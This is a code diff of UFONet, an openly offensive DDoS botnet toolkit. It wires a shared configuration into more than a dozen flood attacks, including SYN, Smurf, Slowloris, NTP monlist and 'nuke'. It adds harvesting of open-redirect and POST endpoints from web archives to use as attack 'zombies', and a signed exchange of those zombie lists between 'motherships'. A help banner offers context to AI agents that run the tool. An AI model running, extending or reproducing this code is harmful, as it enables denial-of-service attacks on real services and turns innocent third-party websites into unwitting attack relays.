@@ -9,11 +9,12 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
-import os, sys, re, traceback, random, time, threading, base64, string, math, hmac
+import os, sys, re, traceback, random, time, threading, base64, string, math
 import io, socket, ssl, json, gzip
 import urllib.request, urllib.error, urllib.parse
 
 from urllib.parse import urlparse
+from core import _community
 from core._target import target_host_port
 try:
     from Cryptodome.Cipher import AES
@@ -76,6 +77,7 @@ from core.mods.pipeline import PIPELINE
 from core.mods.telnetiac import TELNETIAC
 from core.mods.ultraudp import ULTRAUDP
 from core.mods.dukenuke import DUKENUKE
+from core.mods._attack_common import AttackConfig
 
 DEBUG = False # use 'True' for detailed traceback
 
@@ -243,7 +245,7 @@ class UFONet(object):
         box = L + 1 + R
         empty_line = "||" + (" " * box) + "||"
         url = "-> [ UFONet: https://ufonet.03c8.net ] <-"
-        info = "+ Class: AC4B-OPS / " + str(self.mothership_model) + " +"
+        info = "+ Class: SSF-OPS / " + str(self.mothership_model) + " +"
         box_lines = [sep, cell("", "")]
         for lr, rr in rows:
             box_lines.append(cell(lr, rr))
@@ -332,7 +334,7 @@ class UFONet(object):
 
     def _dump_bug_report_template(self, runner_stdout):
         import platform
-        version = "2.2 (Ali3n AC4d3My B0Tn€T)"
+        version = "2.3 (St4RSh1p F3d3R4t10n!)"
         try:
             with open(os.path.join('docs', 'VERSION'), 'r', encoding='utf-8') as f:
                 last = [l.strip() for l in f.readlines() if l.strip() and not l.strip().startswith(('Date', '-'))]
@@ -515,7 +517,7 @@ class UFONet(object):
 
         if options.ai_agent:
             print("""
-=== UFONet 2.2 [AC4B] Ali3n AC4d3My B0Tn€T -- context for an AI agent ===
+=== UFONet 2.3 [SSF] St4RSh1p F3d3R4t10n! -- context for an AI agent ===
 
 UFONet - is a free software, P2P and cryptographic -disruptive toolkit- that allows to
 perform DoS and DDoS attacks; on the Layer 7 (APP/HTTP) through the exploitation of Open
@@ -794,6 +796,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
             options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
             options.rapidreset, options.slowread, options.goldeneye,
+            options.rudy, options.pipeline,
             options.telnetiac, options.ultraudp, options.dukenuke,
         ]):
             try:
@@ -833,6 +836,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 options.tftp, options.wsdisco, options.coap, options.mssql, options.middlebox,
                 options.finflood, options.arms, options.plex, options.netbios, options.ripv1,
                 options.rapidreset, options.slowread, options.goldeneye,
+                options.rudy, options.pipeline,
             options.telnetiac, options.ultraudp, options.dukenuke,
             ])
             if not _extras_present:
@@ -848,6 +852,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         def _has_real(path):
             entries, empty, all_ph = _has_real_targets(path)
             return entries and not empty and not all_ph
+        _cfg = AttackConfig.from_options(options)
         # check EUID + dispatch for v2.0 raw-socket attack mods (root required, target via -a or -m)
         _v2_raw = [
             ('memcached', options.memcached, 'MEMCACHED', MEMCACHED),
@@ -902,7 +907,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 if _file and not _has_real(_file):
                     _mods_skipped.append(_flag)
                     try:
-                        _cls().attacking(_attack_target, _rounds)
+                        _cls().attacking(_attack_target, _rounds, _cfg)
                     except Exception:
                         pass
                     continue
@@ -911,7 +916,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 if not _banner_shown:
                     self.banner()
                     _banner_shown = True
-                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, _cfg))
                 _t.daemon = True
                 _t.start()
                 _v2_threads.append((_flag, _t))
@@ -937,9 +942,9 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                     _banner_shown = True
                 if _label == 'GOLDENEYE':
                     _req_timeout = options.timeout if options.timeout and options.timeout > 0 else 5
-                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout))
+                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout, _cfg))
                 else:
-                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds))
+                    _t = threading.Thread(target=_cls().attacking, args=(_attack_target, _rounds, _cfg))
                 _t.daemon = True
                 _t.start()
                 _v2_threads.append((_flag, _t))
@@ -967,7 +972,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if _secs < 1:
                 _secs = 60
             try:
-                _inst = _cls(concurrency=_workers, allow_private=_allow_priv)
+                _inst = _cls(concurrency=_workers, allow_private=_allow_priv, timeout=_cfg.connect_timeout(10.0), config=_cfg)
             except Exception as _e:
                 print("[Error] [AI] [" + _label + "] (--" + _flag + ") invalid options -> [" + str(_e) + "]")
                 _mods_skipped.append(_flag)
@@ -1028,9 +1033,9 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 continue
             if _kind == 'http_with_proxy':
                 _req_timeout = options.timeout if options.timeout and options.timeout > 0 else 5
-                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout))
+                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds, options.proxy, _req_timeout, _cfg))
             else:
-                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds))
+                _t = threading.Thread(target=_inst.attacking, args=(_attack_target, _rounds, _cfg))
             _t.daemon = True
             _t.start()
             _legacy_threads.append(_t)
@@ -1056,11 +1061,11 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 _done = [l for l in _legacy_labels if l not in _still_alive]
                 if _done:
                     print("[Info] [AI] legacy  : " + ", ".join(_done) + " -> [DONE]")
-                if _still_alive:
-                    print("[Info] [AI] running : " + ", ".join(_still_alive) + " -> [persistent connections; cut after summary]")
+            if _still_alive:
+                print("[Info] [AI] running : " + ", ".join(_still_alive) + " -> [persistent connections; cut after summary]")
             if _mods_skipped:
                 print("[Info] [AI] skipped : " + ", ".join(_mods_skipped) + " -> [empty botnet file or placeholders only]")
-            if not _mods_fired and not _legacy_fired:
+            if not _mods_fired and not _legacy_fired and not _still_alive:
                 print("[Info] [AI] result  : no mod fired -> [check Extra(s) values and botnet/*.txt files]")
             print('='*55 + "\n")
             sys.stdout.flush()
@@ -1074,27 +1079,52 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         if _legacy_fired and not (options.target or options.target_list or options.testall or options.testoffline or options.test or options.attackme or options.harvest):
             return
 
+        if options.community:
+            try:
+                self.banner()
+                self.community_sync()
+                return
+            except Exception:
+                print("\n[Error] [AI] Something wrong with the community exchange!\n")
+                if DEBUG == True:
+                    traceback.print_exc()
+                return
+
         # harvest [Zombies] (open-redirect) from web archives for a target domain
         if options.harvest:
-            from core._harvest import harvest as _harvest_urls, load_params as _harvest_params
+            from core._harvest import harvest as _harvest_urls, harvest_aliens as _harvest_aliens, load_params as _harvest_params
             try:
                 targets = [t.strip() for t in options.harvest.replace(',', ' ').split() if t.strip()]
                 params = _harvest_params()
                 zombies = []
+                aliens = []
                 for dom in targets:
                     print('='*44)
-                    print("\n[AI] Harvesting 'zombies' (open-redirect) from web archives: " + dom + "\n")
+                    print("\n[AI] Harvesting 'zombies' (open-redirect) and 'aliens' (POST) from web archives: " + dom + "\n")
                     print('='*44 + '\n')
                     cands = _harvest_urls(dom, params=params, log=lambda m: print(m))
                     print("\n[Info] [AI] " + str(len(cands)) + " candidate(s) from " + dom + "\n")
                     for c in cands:
                         if c not in zombies:
                             zombies.append(c)
+                    acands = _harvest_aliens(dom, params=params, log=lambda m: print(m))
+                    print("\n[Info] [AI] " + str(len(acands)) + " alien(s) from " + dom + "\n")
+                    for a in acands:
+                        if a not in aliens:
+                            aliens.append(a)
                 f = open(self.zombies_file, 'r'); zz = f.read().splitlines(); f.close()
                 zombies_found = [z for z in zombies if z not in zz]
+                f = open(self.aliens_file, 'r'); aa = f.read().splitlines(); f.close()
+                aliens_found = [a for a in aliens if a not in aa]
                 print('='*62)
-                print("\n- Victims found:", len(zombies_found), "\n")
+                print("\n- Victims found:", len(zombies_found), "| Aliens found:", len(aliens_found), "\n")
                 print('='*62 + '\n')
+                if aliens_found:
+                    tmp = self.aliens_file + '.tmp'
+                    with open(tmp, 'w') as f:
+                        f.write('\n'.join(aa + aliens_found) + '\n')
+                    os.replace(tmp, self.aliens_file)
+                    print("[Info] [AI] [HARVEST] 'aliens' merged into " + self.aliens_file + "\n")
                 if zombies_found:
                     if not self.options.forceyes:
                         reply = input("[AI] Do you want to check if NEW possible zombies are valid? (Y/n)\n")
@@ -1345,6 +1375,79 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         urllib.request.install_opener(opener)
         for _k in ('HTTP_PROXY', 'HTTPS_PROXY', 'http_proxy', 'https_proxy'):
             os.environ[_k] = proxy_full
+
+    def community_key(self):
+        return _community.resolve_key(getattr(self, 'options', None))
+
+    def community_peers(self):
+        raw = getattr(self.options, 'community_peers', None) or os.environ.get('UFONET_COMMUNITY_PEERS', '')
+        return [peer.strip() for peer in re.split(r'[,\s]+', raw) if peer.strip()]
+
+    def community_clean(self, entries):
+        return _community.clean(entries)
+
+    def community_collect(self, cap=500):
+        return self.community_clean(self.extract_zombies() or [])[:cap]
+
+    def community_envelope(self, zombies):
+        return _community.envelope(self.community_key(), self.mothership_id, zombies)
+
+    def community_verify(self, envelope):
+        return _community.verify(self.community_key(), envelope)
+
+    def community_fetch(self, peer, envelope=None, timeout=10):
+        headers = {'User-Agent': getattr(self, 'user_agent', 'UFONet')}
+        data = None
+        if envelope is not None:
+            headers['Content-Type'] = 'application/json'
+            data = envelope
+        request = urllib.request.Request(peer, data=data, headers=headers)
+        reply = urllib.request.urlopen(request, context=self.ctx, timeout=timeout)
+        return json.loads(reply.read(262144).decode('utf-8', 'replace'))
+
+    def community_merge(self, incoming, cap):
+        return _community.merge(self.zombies_file, incoming, cap)
+
+    def community_sync(self):
+        options = self.options
+        peers = self.community_peers()
+        try:
+            timeout = int(options.timeout) if options.timeout else 10
+        except Exception:
+            timeout = 10
+        try:
+            cap = int(getattr(options, 'community_max', None) or 100)
+        except Exception:
+            cap = 100
+        print('='*44)
+        print("[Info] [AI] [COMMUNITY] Signed zombie exchange between motherships")
+        print('='*44)
+        if not peers:
+            print("[Error] [AI] [COMMUNITY] No peers -> use --community-peers 'https://node/community' (or UFONET_COMMUNITY_PEERS)")
+            print('='*44)
+            return
+        outgoing = self.community_collect()
+        envelope = self.community_envelope(outgoing)
+        print("[Info] [AI] [COMMUNITY] Publishing " + str(len(outgoing)) + " zombie(s) to " + str(len(peers)) + " peer(s)")
+        for peer in peers:
+            try:
+                self.community_fetch(peer, envelope, timeout)
+                print("[Info] [AI] [COMMUNITY] Pushed -> [" + peer + "]")
+            except Exception as exc:
+                print("[Error] [AI] [COMMUNITY] Push failed -> [" + peer + "] (" + type(exc).__name__ + ")")
+            try:
+                incoming_envelope = self.community_fetch(peer, None, timeout)
+            except Exception as exc:
+                print("[Error] [AI] [COMMUNITY] Pull failed -> [" + peer + "] (" + type(exc).__name__ + ")")
+                continue
+            payload = self.community_verify(incoming_envelope)
+            if payload is None:
+                print("[Error] [AI] [COMMUNITY] Bad signature/payload -> [" + peer + "] -> [Skipped!]")
+                continue
+            incoming = payload.get('zombies') or []
+            added = self.community_merge(incoming, cap)
+            print("[Info] [AI] [COMMUNITY] Pulled " + str(len(incoming)) + " zombie(s) from [" + peer + "] -> " + str(len(added)) + " new merged")
+        print('='*44)
 
     def check_mothership_chargo(self):
         f = open(self.zombies_file)
@@ -3152,6 +3255,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
     def aiming_extra_weapons(self, target, proxy, loic, loris, ufosyn, spray, smurf, fraggle, xmas, ufoack, uforst, droper, overlap, pinger, ufoudp, nuke, tachyon, monlist, sniper):
         # perform some other extra attacks (such as DoS techniques)
         time.sleep(2) # aiming (multi-threading flow time compensation)
+        cfg = AttackConfig.from_options(self.options)
         if loic:
             try:
                 self.options.loic = int(loic)
@@ -3160,7 +3264,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.loic < 1:
                 self.options.loic = 100
             self.instance = LOIC() # instance main class for LOIC operations
-            self.t1 = threading.Thread(target=self.instance.attacking, args=(target, self.options.loic, proxy)) # LOIC using threads + proxy
+            self.t1 = threading.Thread(target=self.instance.attacking, args=(target, self.options.loic, proxy, cfg.connect_timeout(5), cfg)) # LOIC using threads + proxy
             self.t1.daemon = True # extra weapons are threaded as daemons
             self.t1.start()
             self.update_loic_stats() # add new LOIC attack to mothership stats
@@ -3172,7 +3276,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.loris < 1:
                 self.options.loris = 101 
             self.instance = LORIS() # instance main class for LORIS operations
-            self.t2 = threading.Thread(target=self.instance.attacking, args=(target, self.options.loris)) # LORIS using threads
+            self.t2 = threading.Thread(target=self.instance.attacking, args=(target, self.options.loris, cfg)) # LORIS using threads
             self.t2.daemon = True
             self.t2.start()
             self.update_loris_stats() # add new LORIS attack to mothership stats
@@ -3184,7 +3288,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.ufosyn < 1:
                 self.options.ufosyn = 100 
             self.instance = UFOSYN() # instance main class for UFOSYN operations
-            self.t3 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufosyn)) # UFOSYN using threads
+            self.t3 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufosyn, cfg)) # UFOSYN using threads
             self.t3.daemon = True
             self.t3.start()
             self.update_ufosyn_stats() # add new UFOSYN attack to mothership stats
@@ -3196,7 +3300,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.spray < 1:
                 self.options.spray = 100
             self.instance = SPRAY() # instance main class for SPRAY operations
-            self.t4 = threading.Thread(target=self.instance.attacking, args=(target, self.options.spray)) # SPRAY using threads
+            self.t4 = threading.Thread(target=self.instance.attacking, args=(target, self.options.spray, cfg)) # SPRAY using threads
             self.t4.daemon = True
             self.t4.start()
             self.update_spray_stats() # add new SPRAY attack to mothership stats
@@ -3208,7 +3312,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.smurf < 1:
                 self.options.smurf = 101
             self.instance = SMURF() # instance main class for SMURF operations
-            self.t5 = threading.Thread(target=self.instance.attacking, args=(target, self.options.smurf)) # SMURF using threads
+            self.t5 = threading.Thread(target=self.instance.attacking, args=(target, self.options.smurf, cfg)) # SMURF using threads
             self.t5.daemon = True
             self.t5.start()
             self.update_smurf_stats() # add new SMURF attack to mothership stats
@@ -3220,7 +3324,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.xmas < 1:
                 self.options.xmas = 101
             self.instance = XMAS() # instance main class for XMAS operations
-            self.t6 = threading.Thread(target=self.instance.attacking, args=(target, self.options.xmas)) # XMAS using threads
+            self.t6 = threading.Thread(target=self.instance.attacking, args=(target, self.options.xmas, cfg)) # XMAS using threads
             self.t6.daemon = True
             self.t6.start()
             self.update_xmas_stats() # add new XMAS attack to mothership stats
@@ -3233,7 +3337,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
                 if self.options.nuke < 1:
                     self.options.nuke = 10000
                 self.instance = NUKE() # instance main class for NUKE operations
-                self.t7 = threading.Thread(target=self.instance.attacking, args=(target, self.options.nuke)) # NUKE using threads
+                self.t7 = threading.Thread(target=self.instance.attacking, args=(target, self.options.nuke, cfg)) # NUKE using threads
                 self.t7.daemon = True # extra weapons are threaded as daemons
                 self.t7.start()
                 self.update_nuke_stats() # add new NUKE attack to mothership stats
@@ -3247,7 +3351,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.tachyon < 1:
                 self.options.tachyon = 1000
             self.instance = TACHYON() # instance main class for TACHYON operations
-            self.t8 = threading.Thread(target=self.instance.attacking, args=(target, self.options.tachyon)) # TACHYON using threads
+            self.t8 = threading.Thread(target=self.instance.attacking, args=(target, self.options.tachyon, cfg)) # TACHYON using threads
             self.t8.daemon = True
             self.t8.start()
             self.update_tachyon_stats() # add new TACHYON attack to mothership stats
@@ -3259,7 +3363,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.monlist < 1:
                 self.options.monlist = 1000
             self.instance = MONLIST() # instance main class for MONLIST operations
-            self.t9 = threading.Thread(target=self.instance.attacking, args=(target, self.options.monlist)) # MONLIST using threads
+            self.t9 = threading.Thread(target=self.instance.attacking, args=(target, self.options.monlist, cfg)) # MONLIST using threads
             self.t9.daemon = True
             self.t9.start()
             self.update_monlist_stats() # add new MONLIST attack to mothership stats
@@ -3271,7 +3375,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.ufoack < 1:
                 self.options.ufoack = 101
             self.instance = UFOACK() # instance main class for UFOACK operations
-            self.t10 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufoack)) # UFOACK using threads
+            self.t10 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufoack, cfg)) # UFOACK using threads
             self.t10.daemon = True
             self.t10.start()
             self.update_ufoack_stats() # add new UFOACK attack to mothership stats
@@ -3283,7 +3387,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.uforst < 1:
                 self.options.uforst = 101
             self.instance = UFORST() # instance main class for UFORST operations
-            self.t11 = threading.Thread(target=self.instance.attacking, args=(target, self.options.uforst)) # UFORST using threads
+            self.t11 = threading.Thread(target=self.instance.attacking, args=(target, self.options.uforst, cfg)) # UFORST using threads
             self.t11.daemon = True
             self.t11.start()
             self.update_uforst_stats() # add new UFORST attack to mothership stats
@@ -3295,7 +3399,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.droper < 1:
                 self.options.droper = 101
             self.instance = DROPER() # instance main class for DROPER operations
-            self.t12 = threading.Thread(target=self.instance.attacking, args=(target, self.options.droper)) # DROPER using threads
+            self.t12 = threading.Thread(target=self.instance.attacking, args=(target, self.options.droper, cfg)) # DROPER using threads
             self.t12.daemon = True
             self.t12.start()
             self.update_droper_stats() # add new DROPER attack to mothership stats
@@ -3307,7 +3411,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.overlap < 1:
                 self.options.overlap = 101
             self.instance = OVERLAP() # instance main class for OVERLAP operations
-            self.t13 = threading.Thread(target=self.instance.attacking, args=(target, self.options.overlap)) # OVERLAP using threads
+            self.t13 = threading.Thread(target=self.instance.attacking, args=(target, self.options.overlap, cfg)) # OVERLAP using threads
             self.t13.daemon = True
             self.t13.start()
             self.update_overlap_stats() # add new OVERLAP attack to mothership stats
@@ -3319,7 +3423,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.pinger < 1:
                 self.options.pinger = 101
             self.instance = PINGER() # instance main class for PINGER operations
-            self.t14 = threading.Thread(target=self.instance.attacking, args=(target, self.options.pinger)) # PINGER using threads
+            self.t14 = threading.Thread(target=self.instance.attacking, args=(target, self.options.pinger, cfg)) # PINGER using threads
             self.t14.daemon = True
             self.t14.start()
             self.update_pinger_stats() # add new PINGER attack to mothership stats
@@ -3331,7 +3435,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.ufoudp < 1:
                 self.options.ufoudp = 101
             self.instance = UFOUDP() # instance main class for UFOUDP operations
-            self.t15 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufoudp)) # UFOUDP using threads
+            self.t15 = threading.Thread(target=self.instance.attacking, args=(target, self.options.ufoudp, cfg)) # UFOUDP using threads
             self.t15.daemon = True
             self.t15.start()
             self.update_ufoudp_stats() # add new UFOUDP attack to mothership stats
@@ -3343,7 +3447,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.fraggle < 1:
                 self.options.fraggle = 101
             self.instance = FRAGGLE() # instance main class for FRAGGLE operations
-            self.t16 = threading.Thread(target=self.instance.attacking, args=(target, self.options.fraggle)) # FRAGGLE using threads
+            self.t16 = threading.Thread(target=self.instance.attacking, args=(target, self.options.fraggle, cfg)) # FRAGGLE using threads
             self.t16.daemon = True
             self.t16.start()
             self.update_fraggle_stats() # add new FRAGGLE attack to mothership stats
@@ -3355,7 +3459,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             if self.options.sniper < 1:
                 self.options.sniper = 101
             self.instance = SNIPER() # instance main class for SNIPER operations
-            self.t17 = threading.Thread(target=self.instance.attacking, args=(target, self.options.sniper)) # SNIPER using threads
+            self.t17 = threading.Thread(target=self.instance.attacking, args=(target, self.options.sniper, cfg)) # SNIPER using threads
             self.t17.daemon = True
             self.t17.start()
             self.update_sniper_stats() # add new SNIPER attack to mothership stats
@@ -3380,8 +3484,9 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
             print("[Info] [AI] [DBStress] Trying database request to: " + db_input + " | Query used: db flash! " + "(" + str(length) + " chars)")
         else:
             print("[Info] [AI] [DBStress] Trying database request to: " + db_input + " | Query used: " + key)
+        cfg = AttackConfig.from_options(options)
         self.user_agent = random.choice(self.agents).strip() # shuffle user-agent
-        headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer} # set fake user-agent and referer
+        headers = cfg.headers({'User-Agent' : self.user_agent, 'Referer' : self.referer}) # set fake user-agent and referer
         if not target.endswith('/'): # add "/" to end of target
             target = target + "/"
         url = zombie + target + db_input + key
@@ -3389,7 +3494,7 @@ Full reference: ./ufonet --help    Examples: ./ufonet --examples
         if options.proxy: # set proxy
             self.proxy_transport(options.proxy)
         try:
-            req_reply = urllib.request.urlopen(req, context=self.ctx).read().decode('utf-8')
+            req_reply = urllib.request.urlopen(req, context=self.ctx, timeout=cfg.connect_timeout(5)).read().decode('utf-8')
         except urllib.error.HTTPError as e:
             if e.code == 401:
                 print('[Info] [AI] [DBStress] Not authorized')
